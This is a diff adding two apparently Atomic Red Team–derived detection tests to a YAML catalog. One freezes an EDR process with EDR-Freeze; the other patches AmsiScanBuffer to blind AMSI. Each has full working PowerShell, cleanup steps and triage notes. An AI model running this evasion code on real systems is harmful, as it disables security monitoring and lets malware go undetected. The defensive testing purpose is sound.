@@ -3837,3 +3837,206 @@ tests:
     references:
       - https://attack.mitre.org/techniques/T1685/
       - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: a58212c5-c91b-4de0-ba23-1471254cc20b
+    name: Protected process frozen with EDR-Freeze through WerFaultSecure.exe
+    description: Runs EDR-Freeze, which starts Windows' own WerFaultSecure.exe against a Protected Process Light process
+      and pauses it mid-dump, so every thread of the protected process stays suspended for a set time. Pointed at
+      an EDR or antivirus process, this blinds it without stopping it. The default target is SecurityHealthService.
+    source:
+      type: art
+      art_guid: cbb2573a-a6ad-4c87-aef8-6e175598559b
+      art_name: Freeze PPL-protected process with EDR-Freeze
+      changes: ART's command passes $#{processName}, which becomes an undefined variable, so Get-Process fails before
+        anything is frozen; this test uses the name directly. EDR-Freeze comes from the hash-pinned manifest instead
+        of being downloaded and unpacked next to the script; ART's SeDebugPrivilege C# code is kept; the freeze lasts
+        freeze_ms (15 s by default) and the test waits for EDR-Freeze to finish; success checks every thread of the
+        target was suspended during the freeze and running again afterwards; cleanup stops only the EDR-Freeze process
+        the test started and its WerFaultSecure.exe child, and checks the target is not left suspended.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      processName:
+        description: Name of the Protected Process Light process to freeze (without .exe).
+        type: string
+        default: SecurityHealthService
+      freeze_ms:
+        description: How long to keep the process frozen, in milliseconds.
+        type: string
+        default: '15000'
+    dependencies:
+      - tool: edr-freeze
+      - check: if (Get-Process -Name "#{processName}" -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The target process is running
+    execute:
+      shell: powershell
+      command: |
+        Add-Type -TypeDefinition @"
+        using System;
+        using System.Runtime.InteropServices;
+
+        public class TokenAdjuster {
+            [DllImport("advapi32.dll", SetLastError = true)]
+            public static extern bool OpenProcessToken(IntPtr ProcessHandle, uint DesiredAccess, out IntPtr TokenHandle);
+
+            [DllImport("advapi32.dll", SetLastError = true)]
+            public static extern bool LookupPrivilegeValue(string lpSystemName, string lpName, out long lpLuid);
+
+            [DllImport("advapi32.dll", SetLastError = true)]
+            public static extern bool AdjustTokenPrivileges(IntPtr TokenHandle, bool DisableAllPrivileges,
+                ref TOKEN_PRIVILEGES NewState, uint BufferLength, IntPtr PreviousState, IntPtr ReturnLength);
+
+            [StructLayout(LayoutKind.Sequential, Pack = 1)]
+            public struct TOKEN_PRIVILEGES {
+                public int PrivilegeCount;
+                public long Luid;
+                public int Attributes;
+            }
+
+            public const int SE_PRIVILEGE_ENABLED = 0x00000002;
+            public const uint TOKEN_ADJUST_PRIVILEGES = 0x0020;
+            public const uint TOKEN_QUERY = 0x0008;
+
+            public static bool EnableSeDebugPrivilege() {
+                IntPtr hToken;
+                if (!OpenProcessToken(System.Diagnostics.Process.GetCurrentProcess().Handle, TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, out hToken))
+                    return false;
+
+                long luid;
+                if (!LookupPrivilegeValue(null, "SeDebugPrivilege", out luid))
+                    return false;
+
+                TOKEN_PRIVILEGES tp = new TOKEN_PRIVILEGES();
+                tp.PrivilegeCount = 1;
+                tp.Luid = luid;
+                tp.Attributes = SE_PRIVILEGE_ENABLED;
+
+                return AdjustTokenPrivileges(hToken, false, ref tp, 0, IntPtr.Zero, IntPtr.Zero);
+            }
+        }
+        "@
+
+        if (-not [TokenAdjuster]::EnableSeDebugPrivilege()) { Write-Error "could not enable SeDebugPrivilege"; exit 1 }
+        $t = Get-Process -Name "#{processName}" -ErrorAction Stop | Select-Object -First 1
+        Write-Output "Target: $($t.ProcessName) PID $($t.Id)"
+        $f = Start-Process -FilePath "#{tool:edr-freeze}" -ArgumentList "$($t.Id) #{freeze_ms}" -PassThru -WindowStyle Hidden
+        Set-Content -Path "$env:TEMP\simtest-T1685-edrfreeze.pid" -Value $f.Id
+        Start-Sleep -Seconds 4
+        $t.Refresh()
+        $running = $(@($t.Threads | Where-Object { $_.ThreadState -ne "Wait" -or $_.WaitReason -ne "Suspended" }).Count)
+        Write-Output "Threads of the target not suspended during the freeze: $running of $($t.Threads.Count)"
+        $f.WaitForExit(#{freeze_ms} + 30000) | Out-Null
+        Start-Sleep -Seconds 2
+        $t.Refresh()
+        $after = $(@($t.Threads | Where-Object { $_.ThreadState -ne "Wait" -or $_.WaitReason -ne "Suspended" }).Count)
+        Write-Output "Threads running after the freeze: $after of $($t.Threads.Count)"
+        if ($running -ne 0 -or $after -eq 0) { exit 1 }
+        exit 0
+      timeout_seconds: 600
+    success_criteria: Every thread of the target is suspended during the freeze and running again afterwards.
+    cleanup:
+      shell: powershell
+      command: |
+        $f = "$env:TEMP\simtest-T1685-edrfreeze.pid"
+        if (Test-Path $f) {
+          $id = [int](Get-Content $f -Raw).Trim()
+          Get-CimInstance Win32_Process -Filter "ParentProcessId=$id" -ErrorAction SilentlyContinue | Where-Object { $_.Name -eq "WerFaultSecure.exe" } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+          $p = Get-Process -Id $id -ErrorAction SilentlyContinue
+          if ($p -and $p.ProcessName -like "EDR-Freeze*") { Stop-Process -Id $id -Force -ErrorAction SilentlyContinue }
+          Remove-Item $f -Force
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1685-edrfreeze.pid") { exit 1 }
+        $t = Get-Process -Name "#{processName}" -ErrorAction SilentlyContinue | Select-Object -First 1
+        if ($t -and @($t.Threads | Where-Object { $_.ThreadState -ne "Wait" -or $_.WaitReason -ne "Suspended" }).Count -eq 0) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: WerFaultSecure.exe started by something other than WerFault.exe or the Windows Error Reporting service,
+        especially with a protected process's PID on its command line and a short life; an EDR or antivirus agent
+        that stops sending heartbeats for a short time; EDR-Freeze_*.exe in process telemetry.
+      false_positives: WerFaultSecure.exe runs legitimately when a protected process crashes; its parent and the absence
+        of a crash (no Application Error event) are what distinguish this.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+      - https://github.com/TwoSevenOneT/EDR-Freeze
+
+  - id: fe919463-7a32-4f76-a0bf-575f8d9d4791
+    name: AMSI blinded in PowerShell by patching AmsiScanBuffer
+    description: Overwrites the start of AmsiScanBuffer in the PowerShell process's own copy of amsi.dll so it always
+      reports content as clean (mov al, 1; ret), the most common way PowerShell malware turns AMSI off.
+    source:
+      type: art
+      art_guid: ff543dd9-4537-458c-b297-c85ae1939e34
+      art_name: AMSI Bypass - Patching AmsiScanBuffer
+      changes: ART's patch is used as is; the patch lives only in the PowerShell process running the test, which exits
+        afterwards, so nothing needs cleaning up; the test fails if amsi.dll is not loaded (ART patches address 0
+        without checking); success checks the patch bytes are in place; it also runs the AMSI test sample string,
+        built at run time, and reports whether AMSI still caught it.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        Add-Type -MemberDefinition @'
+          [DllImport("kernel32.dll")]
+          public static extern IntPtr GetModuleHandle(string lpModuleName);
+
+          [DllImport("kernel32.dll")]
+          public static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+
+          [DllImport("kernel32.dll")]
+          public static extern bool VirtualProtect(IntPtr lpAddress, UIntPtr dwSize, uint flNewProtect, out uint lpflOldProtect);
+        '@ -Name "Win32" -Namespace "AMSI"
+
+        $hAmsi = [AMSI.Win32]::GetModuleHandle("amsi.dll")
+        if ($hAmsi -eq [IntPtr]::Zero) { Write-Error "amsi.dll is not loaded in this PowerShell"; exit 1 }
+        $addr = [AMSI.Win32]::GetProcAddress($hAmsi, "AmsiScanBuffer")
+
+        $oldProtect = 0
+        if ([IntPtr]::Size -eq 8) {
+          $patch = [byte[]]@(0xB0, 0x01, 0xC3)
+        } else {
+          $patch = [byte[]]@(0xB0, 0x01, 0xC2, 0x18, 0x00)
+        }
+
+        [AMSI.Win32]::VirtualProtect($addr, [UIntPtr]::new($patch.Length), 0x40, [ref]$oldProtect) | Out-Null
+        [System.Runtime.InteropServices.Marshal]::Copy($patch, 0, $addr, $patch.Length)
+        [AMSI.Win32]::VirtualProtect($addr, [UIntPtr]::new($patch.Length), $oldProtect, [ref]$oldProtect) | Out-Null
+        $now = New-Object byte[] $patch.Length
+        [System.Runtime.InteropServices.Marshal]::Copy($addr, $now, 0, $patch.Length)
+        if (Compare-Object $now $patch) { Write-Error "AmsiScanBuffer was not patched"; exit 1 }
+        Write-Output "AmsiScanBuffer is patched"
+        $s = "AMSI Test Sample: " + "7e72c3ce-861b-4339-8740-0ac1484c1386"
+        try { & ([scriptblock]::Create("'$s'")) | Out-Null; Write-Output "AMSI test sample ran without being blocked" } catch { Write-Output "AMSI still blocked the test sample: $_" }
+        exit 0
+    success_criteria: AmsiScanBuffer in the test's PowerShell process starts with the patch bytes.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Script block logging (4104) of the patch code: GetProcAddress for AmsiScanBuffer, VirtualProtect with
+        0x40 and the bytes B0 01 C3; AMSI itself often detects the patch before it runs; EDR memory-integrity alerts
+        for amsi.dll modified in a PowerShell process.'
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+      - https://i.blackhat.com/briefings/asia/2018/asia-18-Tal-Liberman-Documenting-the-Undocumented-The-Rise-and-Fall-of-AMSI.pdf
